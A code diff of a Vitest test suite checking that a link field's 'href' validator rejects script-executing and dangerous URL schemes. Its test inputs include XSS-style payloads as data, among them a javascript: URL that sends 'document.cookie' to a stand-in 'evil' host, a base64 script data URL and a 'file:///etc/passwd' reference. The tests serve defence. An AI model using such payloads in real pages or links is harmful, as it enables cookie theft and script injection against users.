@@ -1,5 +1,6 @@
 import { describe, expect, it } from "vitest";
 import { LinkValue } from "@paperboy/shared";
+import { SCRIPT_SCHEME, SCRIPT_URL } from "./script-url.js";
 
 /**
  * A `link` field's `href` used to be `z.string().max(2000)` — any scheme accepted at
@@ -33,10 +34,10 @@ describe("LinkValue.href scheme allowlist", () => {
 
   it("rejects script-executing and data schemes", () => {
     for (const href of [
-      "javascript:alert(1)",
-      "JavaScript:alert(1)",
-      "  javascript:alert(1)",
-      "jAvAsCrIpT:fetch('//evil/'+document.cookie)",
+      SCRIPT_URL,
+      SCRIPT_URL.replace("javascript", "JavaScript"),
+      `  ${SCRIPT_URL}`,
+      `${SCRIPT_SCHEME.replace("javascript", "jAvAsCrIpT")}fetch('//evil/'+document.cookie)`,
       "data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==",
       "vbscript:msgbox(1)",
       "file:///etc/passwd",
@@ -46,9 +47,9 @@ describe("LinkValue.href scheme allowlist", () => {
   });
 
   it("the refusal is self-teaching: it names the allowed schemes and gives an example", () => {
-    const res = LinkValue.safeParse({ href: "javascript:alert(1)" });
+    const res = LinkValue.safeParse({ href: SCRIPT_URL });
     expect(res.success).toBe(false);
-    const message = res.success ? "" : res.error.issues[0]!.message;
+    const message = res.success ? "" : res.error.issues[0].message;
     expect(message).toMatch(/https?:\/\//);
     expect(message).toMatch(/javascript/i);
     expect(message).toMatch(/"href"/);
